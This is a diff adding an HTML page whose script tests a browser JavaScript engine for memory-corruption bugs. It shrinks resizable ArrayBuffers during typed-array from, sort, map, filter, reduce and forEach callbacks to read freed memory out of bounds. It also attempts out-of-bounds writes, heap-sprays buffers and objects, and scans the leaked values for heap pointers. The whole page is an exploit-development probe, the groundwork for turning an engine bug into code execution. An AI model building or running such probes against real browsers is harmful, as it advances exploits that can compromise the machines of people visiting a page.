@@ -1,0 +1,332 @@
+<!DOCTYPE html>
+<html><head><title>v105 OOB-READ verify</title>
+<style>body{background:#000;color:#0f0;font:11px monospace;white-space:pre-wrap;word-break:break-all}</style>
+</head><body>
+<div id="out"></div>
+<script>
+var o = document.getElementById('out');
+var l = '';
+function p(s) { l += s + '\n'; o.textContent = l; }
+p('BUILD:v105 OOB Read verification + heap spray');
+
+// ============================================
+// T1: Confirm OOB read — does from() read freed memory?
+// ============================================
+p('');
+p('=== T1: OOB Read confirmation ===');
+(function() {
+  if (typeof ArrayBuffer.prototype.resize === 'undefined') { p('T1: no RAB'); return; }
+
+  // Test 1a: Read OOB with known pattern, then verify
+  try {
+    var SIZE = 800; // 100 Float64s
+    var MAX = 8000;
+    var rab = new ArrayBuffer(SIZE, {maxByteLength: MAX});
+    var src = new Float64Array(rab);
+    // Fill with recognizable pattern
+    for (var i = 0; i < 100; i++) src[i] = 0xDEAD0000 + i;
+
+    var oobValues = [];
+    var resized = false;
+    var result = Float64Array.from(src, function(val, idx) {
+      if (idx === 5 && !resized) {
+        rab.resize(40); // Shrink to 5 Float64s (40 bytes)
+        resized = true;
+        p('T1a: SHRUNK at idx=5, src.len=' + src.length);
+      }
+      if (idx >= 5) oobValues.push({idx: idx, val: val});
+      return val;
+    });
+
+    p('T1a: result.len=' + result.length);
+    p('T1a: OOB values read after shrink:');
+    for (var i = 0; i < oobValues.length; i++) {
+      var v = oobValues[i];
+      var expected = 0xDEAD0000 + v.idx;
+      var match = (v.val === expected) ? 'ORIGINAL' : 'DIFFERENT';
+      p('  [' + v.idx + '] = ' + v.val + ' (' + match + ', expected ' + expected + ')');
+    }
+  } catch(e) { p('T1a err: ' + e.message.substring(0,80)); }
+
+  // Test 1b: Shrink, then spray new data into freed region, then read OOB
+  try {
+    var SIZE2 = 800;
+    var rab2 = new ArrayBuffer(SIZE2, {maxByteLength: 8000});
+    var src2 = new Float64Array(rab2);
+    for (var i = 0; i < 100; i++) src2[i] = 0xAAAA0000 + i;
+
+    var oobValues2 = [];
+    var resized2 = false;
+    var result2 = Float64Array.from(src2, function(val, idx) {
+      if (idx === 2 && !resized2) {
+        rab2.resize(16); // Shrink to 2 Float64s
+        resized2 = true;
+        p('T1b: SHRUNK at idx=2, src2.len=' + src2.length);
+
+        // Spray ArrayBuffers to try to fill freed space
+        var spray = [];
+        for (var j = 0; j < 200; j++) {
+          var ab = new ArrayBuffer(800);
+          var view = new Float64Array(ab);
+          for (var k = 0; k < view.length; k++) view[k] = 0xBBBB0000 + j * 1000 + k;
+          spray.push(ab);
+        }
+        p('T1b: sprayed 200 buffers after shrink');
+      }
+      if (idx >= 2) oobValues2.push({idx: idx, val: val});
+      return val;
+    });
+
+    p('T1b: OOB values after shrink+spray:');
+    for (var i = 0; i < Math.min(oobValues2.length, 20); i++) {
+      var v = oobValues2[i];
+      var origExpected = 0xAAAA0000 + v.idx;
+      var sprayMatch = (v.val >= 0xBBBB0000) ? 'SPRAY!' : ((v.val === origExpected) ? 'ORIGINAL' : 'OTHER');
+      p('  [' + v.idx + '] = ' + v.val + ' (' + sprayMatch + ')');
+    }
+  } catch(e) { p('T1b err: ' + e.message.substring(0,80)); }
+
+  // Test 1c: Check if we can read actual heap pointers
+  try {
+    var SIZE3 = 800;
+    var rab3 = new ArrayBuffer(SIZE3, {maxByteLength: 8000});
+    var src3 = new Float64Array(rab3);
+    src3.fill(0); // zero fill
+
+    var oobValues3 = [];
+    var resized3 = false;
+    var result3 = Float64Array.from(src3, function(val, idx) {
+      if (idx === 1 && !resized3) {
+        rab3.resize(8); // Shrink to 1 Float64
+        resized3 = true;
+        // Spray objects (not ArrayBuffers) to put JSValues in freed space
+        var objs = [];
+        for (var j = 0; j < 500; j++) {
+          objs.push({a: j, b: 'str' + j, c: [j, j+1, j+2]});
+        }
+        p('T1c: SHRUNK + sprayed 500 objects');
+      }
+      if (idx >= 1) oobValues3.push({idx: idx, val: val});
+      return val;
+    });
+
+    p('T1c: OOB values (looking for heap pointers):');
+    for (var i = 0; i < Math.min(oobValues3.length, 30); i++) {
+      var v = oobValues3[i];
+      // Check if value looks like a pointer (large integer, not NaN)
+      var hex = '';
+      if (v.val !== 0 && isFinite(v.val)) {
+        // Convert float64 bits to hex
+        var buf = new ArrayBuffer(8);
+        new Float64Array(buf)[0] = v.val;
+        var bytes = new Uint8Array(buf);
+        for (var b = 7; b >= 0; b--) hex += ('0' + bytes[b].toString(16)).slice(-2);
+      }
+      var indicator = '';
+      if (v.val === 0) indicator = 'ZERO';
+      else if (!isFinite(v.val)) indicator = 'NaN/Inf';
+      else if (hex.substring(0,4) === '0000' || hex.substring(0,4) === '7fff') indicator = 'POINTER?';
+      else indicator = 'float';
+      p('  [' + v.idx + '] = ' + v.val + ' (0x' + hex + ') ' + indicator);
+    }
+  } catch(e) { p('T1c err: ' + e.message.substring(0,80)); }
+})();
+
+// ============================================
+// T2: OOB write attempt via sort + resize
+// ============================================
+p('');
+p('=== T2: OOB Write via sort + resize ===');
+(function() {
+  if (typeof ArrayBuffer.prototype.resize === 'undefined') { p('T2: no RAB'); return; }
+
+  // Sort READS and WRITES to the same buffer
+  // If we resize during sort, it might write to OOB indices
+  try {
+    var SIZE = 160; // 20 Float64s
+    var rab = new ArrayBuffer(SIZE, {maxByteLength: 1600});
+    var arr = new Float64Array(rab);
+    // Fill with descending values to force many swaps
+    for (var i = 0; i < 20; i++) arr[i] = 20 - i;
+
+    // Place a "canary" buffer right after (try to)
+    var canary = new ArrayBuffer(160);
+    var canaryView = new Float64Array(canary);
+    canaryView.fill(0xCAFE);
+    p('T2a: canary before sort: [0]=' + canaryView[0]);
+
+    var sortCount = 0;
+    var resizedInSort = false;
+    try {
+      arr.sort(function(a, b) {
+        sortCount++;
+        if (sortCount === 10 && !resizedInSort) {
+          rab.resize(32); // Shrink to 4 Float64s during sort
+          resizedInSort = true;
+          p('T2a: RESIZED IN SORT at comparison #' + sortCount + ', arr.len=' + arr.length);
+        }
+        return a - b;
+      });
+      p('T2a: sort done, arr.len=' + arr.length + ' comparisons=' + sortCount);
+      // Check if sort wrote beyond shrunk boundary
+      rab.resize(160); // Grow back
+      p('T2a: after regrow, arr[4]=' + arr[4] + ' arr[10]=' + arr[10] + ' arr[19]=' + arr[19]);
+    } catch(e) { p('T2a sort err: ' + e.message.substring(0,60)); }
+
+    p('T2a: canary after sort: [0]=' + canaryView[0] + ' (should be 0xCAFE=' + 0xCAFE + ')');
+  } catch(e) { p('T2a err: ' + e.message.substring(0,80)); }
+
+  // Test 2b: Use Uint8Array.from() to try writing OOB
+  // from() WRITES to the result array. If result is RAB-backed, we might write OOB
+  try {
+    var rab2 = new ArrayBuffer(100, {maxByteLength: 1000});
+    var target = new Uint8Array(rab2);
+    target.fill(0); // zero the buffer
+
+    // Create source that resizes the TARGET's RAB during from()
+    var source = {
+      length: 100,
+      0: 0xAA, 1: 0xBB, 2: 0xCC
+    };
+    for (var i = 3; i < 100; i++) source[i] = i;
+
+    // But from() creates a NEW TypedArray, not writing to our target...
+    // Let me try a different approach: forEach that WRITES to the RAB array
+    var rab3 = new ArrayBuffer(80, {maxByteLength: 800});
+    var writeArr = new Uint8Array(rab3);
+    writeArr.fill(0);
+
+    var readArr = new Uint8Array(80);
+    for (var i = 0; i < 80; i++) readArr[i] = 0xDD;
+
+    var writeResized = false;
+    readArr.forEach(function(val, idx) {
+      if (idx === 10 && !writeResized) {
+        rab3.resize(10); // Shrink target while writing to it
+        writeResized = true;
+        p('T2b: SHRUNK write target at idx=10');
+      }
+      try {
+        writeArr[idx] = val; // Write to shrunk RAB-backed array
+      } catch(e) {}
+    });
+
+    // Check if OOB write happened
+    rab3.resize(80); // Grow back
+    var oobWritten = false;
+    for (var i = 10; i < 80; i++) {
+      if (writeArr[i] !== 0) {
+        if (!oobWritten) {
+          p('T2b: OOB WRITE DETECTED at idx=' + i + ' val=' + writeArr[i]);
+          oobWritten = true;
+        }
+      }
+    }
+    if (!oobWritten) p('T2b: no OOB write detected');
+  } catch(e) { p('T2b err: ' + e.message.substring(0,80)); }
+})();
+
+// ============================================
+// T3: map() OOB read verification
+// ============================================
+p('');
+p('=== T3: map() OOB read ===');
+(function() {
+  if (typeof ArrayBuffer.prototype.resize === 'undefined') { p('T3: no RAB'); return; }
+
+  try {
+    var rab = new ArrayBuffer(160, {maxByteLength: 1600});
+    var arr = new Float64Array(rab);
+    for (var i = 0; i < 20; i++) arr[i] = 0xFACE0000 + i;
+
+    var oobVals = [];
+    var resized = false;
+    var mapped = arr.map(function(val, idx) {
+      if (idx === 3 && !resized) {
+        rab.resize(24); // Shrink to 3 Float64s
+        resized = true;
+        p('T3: SHRUNK at idx=3, arr.len=' + arr.length);
+      }
+      oobVals.push({idx: idx, val: val});
+      return val * 2;
+    });
+
+    p('T3: mapped.len=' + mapped.length);
+    p('T3: OOB values from map():');
+    for (var i = 3; i < Math.min(oobVals.length, 15); i++) {
+      var v = oobVals[i];
+      var expected = 0xFACE0000 + v.idx;
+      p('  [' + v.idx + '] val=' + v.val + ' (' + (v.val === expected ? 'ORIGINAL' : (v.val === 0 ? 'ZERO' : 'CHANGED')) + ')');
+    }
+  } catch(e) { p('T3 err: ' + e.message.substring(0,80)); }
+})();
+
+// ============================================
+// T4: filter() OOB read
+// ============================================
+p('');
+p('=== T4: filter() OOB read ===');
+(function() {
+  if (typeof ArrayBuffer.prototype.resize === 'undefined') { p('T4: no RAB'); return; }
+
+  try {
+    var rab = new ArrayBuffer(160, {maxByteLength: 1600});
+    var arr = new Float64Array(rab);
+    for (var i = 0; i < 20; i++) arr[i] = 0xBEEF0000 + i;
+
+    var oobVals = [];
+    var resized = false;
+    var filtered = arr.filter(function(val, idx) {
+      if (idx === 3 && !resized) {
+        rab.resize(24);
+        resized = true;
+        p('T4: SHRUNK at idx=3, arr.len=' + arr.length);
+      }
+      if (idx >= 3) oobVals.push({idx: idx, val: val});
+      return true;
+    });
+
+    p('T4: filtered.len=' + filtered.length);
+    for (var i = 0; i < Math.min(oobVals.length, 10); i++) {
+      var v = oobVals[i];
+      var expected = 0xBEEF0000 + v.idx;
+      p('  [' + v.idx + '] = ' + v.val + ' (' + (v.val === expected ? 'ORIGINAL' : (v.val === 0 ? 'ZERO' : 'CHANGED')) + ')');
+    }
+  } catch(e) { p('T4 err: ' + e.message.substring(0,80)); }
+})();
+
+// ============================================
+// T5: reduce() OOB read
+// ============================================
+p('');
+p('=== T5: reduce() OOB read ===');
+(function() {
+  if (typeof ArrayBuffer.prototype.resize === 'undefined') { p('T5: no RAB'); return; }
+
+  try {
+    var rab = new ArrayBuffer(80, {maxByteLength: 800});
+    var arr = new Float64Array(rab);
+    for (var i = 0; i < 10; i++) arr[i] = 0xFEED0000 + i;
+
+    var oobVals = [];
+    var resized = false;
+    var reduced = arr.reduce(function(acc, val, idx) {
+      if (idx === 2 && !resized) {
+        rab.resize(16);
+        resized = true;
+        p('T5: SHRUNK at idx=2, arr.len=' + arr.length);
+      }
+      if (idx >= 2) oobVals.push({idx: idx, val: val});
+      return acc + (val || 0);
+    }, 0);
+
+    p('T5: reduce result=' + reduced);
+    for (var i = 0; i < oobVals.length; i++) {
+      var v = oobVals[i];
+      p('  [' + v.idx + '] = ' + v.val + ' (' + (v.val === 0 ? 'ZERO' : 'HAS_DATA') + ')');
+    }
+  } catch(e) { p('T5 err: ' + e.message.substring(0,80)); }
+})();
+
+setTimeout(function() { p(''); p('=== ALL DONE ==='); }, 5000);
+</script></body></html>
